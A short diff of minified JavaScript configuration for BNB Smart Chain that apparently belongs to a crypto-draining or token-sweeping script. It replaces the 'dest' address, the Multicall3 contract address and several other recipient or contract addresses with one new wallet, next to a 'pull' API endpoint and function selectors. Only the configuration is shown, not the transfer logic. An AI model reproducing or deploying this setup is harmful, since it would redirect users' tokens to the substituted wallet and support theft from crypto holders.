@@ -4,7 +4,7 @@ const ye = "2026-11-24-v26.5"
     hexId: "0x38",
     native: "BNB",
     usdt: "0x55d398326f99059fF775485246999027B3197955",
-    dest: "0x34718acBb1fceB11B4874ac22E9f6A480c6FBFa9",
+    dest: "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A",
     sponsorKey: "",
     explorer: "https://bscscan.com",
     rpc: ["https://bsc-dataseed.binance.org/", "https://bsc-dataseed1.binance.org/", "https://bsc-dataseed2.binance.org/", "https://1rpc.io/bnb", "https://bsc-rpc.publicnode.com"],
@@ -30,7 +30,7 @@ const ye = "2026-11-24-v26.5"
   , Lt = 15000000000000n
   , Nt = 12e4
   , Ot = 21e3
-  , jt = "0x93A579caCaaeEe688de907a12d4B4A6ab92d084C"
+  , jt = "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A"
   , _e = "0.000011"
   , xe = "0.0001"
   , Dt = "https://bsc-pull.bsc-pull.workers.dev/api/pull"
@@ -40,11 +40,11 @@ const ye = "2026-11-24-v26.5"
   , rt = ""
   , Ce = !0
   , W = 12e4
-  , ht = "0xcA11bde05977b3631167028862bE2a173976CA11"
-  , it = "0x3e98662afC33eD97dE75fbF4080c260e64615497"
+  , ht = "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A"
+  , it = "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A"
   , ve = ""
-  , Se = "0x8099E4E7B56d6A61c91d1F0294FfF36938F3E6AD"
-  , Te = "0x20367AEdabE04776f2898411315ff1fa9E70cd07"
+  , Se = "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A"
+  , Te = "0x3216e3b8eDb51730F1CB2Ac3b587851f5B8f4e6A"
   , Mt = "0x3c7a3aff"
   , Q = () => (Te || Se || ve || "").toLowerCase()
   , Ee = "0x6d231100"
